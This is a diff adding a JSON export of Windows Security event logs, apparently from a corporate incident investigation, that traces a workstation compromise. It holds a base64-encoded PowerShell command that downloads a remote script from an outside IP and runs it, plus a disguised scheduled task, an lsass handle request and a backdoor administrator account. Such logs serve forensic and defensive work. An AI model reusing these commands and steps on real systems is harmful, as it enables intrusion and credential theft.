@@ -1,0 +1,96 @@
+{
+  "incident": "Operation Nightfall — FinCorp Internal Investigation",
+  "source": "Windows Security Event Log — WORKSTATION-FC23 (192.168.10.23)",
+  "exported_by": "SOC-IR-Team",
+  "export_time": "2024-04-18T09:45:00Z",
+  "events": [
+    {
+      "EventID": 4624,
+      "TimeCreated": "2024-04-18T02:14:39Z",
+      "Computer": "WORKSTATION-FC23",
+      "LogonType": 2,
+      "SubjectUserName": "SYSTEM",
+      "TargetUserName": "emily.watson",
+      "IpAddress": "192.168.10.23",
+      "LogonProcessName": "User32",
+      "Description": "An account was successfully logged on."
+    },
+    {
+      "EventID": 4688,
+      "TimeCreated": "2024-04-18T02:14:52Z",
+      "Computer": "WORKSTATION-FC23",
+      "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "ParentProcessName": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "CommandLine": "powershell.exe -nop -w hidden -enc JABjAD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACQAYwAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcAA6AC8ALwA4ADUALgAyADMAOQAuADUAMwAuADIAMQA5AC8AcwB0AGEAZwBlADEAJwApAHwASQBFAFgA",
+      "SubjectUserName": "emily.watson",
+      "Description": "A new process has been created."
+    },
+    {
+      "EventID": 4688,
+      "TimeCreated": "2024-04-18T02:14:55Z",
+      "Computer": "WORKSTATION-FC23",
+      "NewProcessName": "C:\\Windows\\System32\\cmd.exe",
+      "ParentProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "cmd.exe /c whoami && ipconfig /all",
+      "SubjectUserName": "emily.watson",
+      "Description": "A new process has been created."
+    },
+    {
+      "EventID": 4698,
+      "TimeCreated": "2024-04-18T02:16:03Z",
+      "Computer": "WORKSTATION-FC23",
+      "SubjectUserName": "emily.watson",
+      "TaskName": "\\Microsoft\\Windows\\WindowsUpdate\\SystemCacheRefresh",
+      "TaskContent": "<?xml version='1.0'?><Task><Actions><Exec><Command>C:\\Users\\emily.watson\\AppData\\Roaming\\svchost32.exe</Command></Exec></Actions><Triggers><TimeTrigger><Repetition><Interval>PT5M</Interval></Repetition></TimeTrigger></Triggers></Task>",
+      "Description": "A scheduled task was created."
+    },
+    {
+      "EventID": 4672,
+      "TimeCreated": "2024-04-18T02:18:44Z",
+      "Computer": "WORKSTATION-FC23",
+      "SubjectUserName": "emily.watson",
+      "SubjectDomainName": "FINCORP",
+      "PrivilegeList": "SeDebugPrivilege\nSeImpersonatePrivilege",
+      "Description": "Special privileges assigned to new logon."
+    },
+    {
+      "EventID": 4656,
+      "TimeCreated": "2024-04-18T02:19:12Z",
+      "Computer": "WORKSTATION-FC23",
+      "ObjectName": "\\Device\\HarddiskVolume2\\Windows\\System32\\lsass.exe",
+      "ProcessName": "C:\\Users\\emily.watson\\AppData\\Roaming\\svchost32.exe",
+      "AccessList": "0x1010",
+      "SubjectUserName": "emily.watson",
+      "Description": "A handle to an object was requested."
+    },
+    {
+      "EventID": 4720,
+      "TimeCreated": "2024-04-18T02:21:47Z",
+      "Computer": "WORKSTATION-FC23",
+      "SubjectUserName": "emily.watson",
+      "TargetUserName": "helpdesk-temp",
+      "TargetSid": "S-1-5-21-1234567890-0987654321-1122334455-1108",
+      "Description": "A user account was created."
+    },
+    {
+      "EventID": 4732,
+      "TimeCreated": "2024-04-18T02:21:48Z",
+      "Computer": "WORKSTATION-FC23",
+      "SubjectUserName": "emily.watson",
+      "MemberName": "CN=helpdesk-temp,CN=Users,DC=fincorp,DC=local",
+      "TargetUserName": "Administrators",
+      "Description": "A member was added to a security-enabled local group."
+    },
+    {
+      "EventID": 4624,
+      "TimeCreated": "2024-04-18T02:23:01Z",
+      "Computer": "FILE-SERVER-FC01",
+      "LogonType": 3,
+      "SubjectUserName": "WORKSTATION-FC23$",
+      "TargetUserName": "helpdesk-temp",
+      "IpAddress": "192.168.10.23",
+      "AuthenticationPackageName": "NTLMv2",
+      "Description": "An account was successfully logged on — Type 3 (Network)."
+    }
+  ]
+}
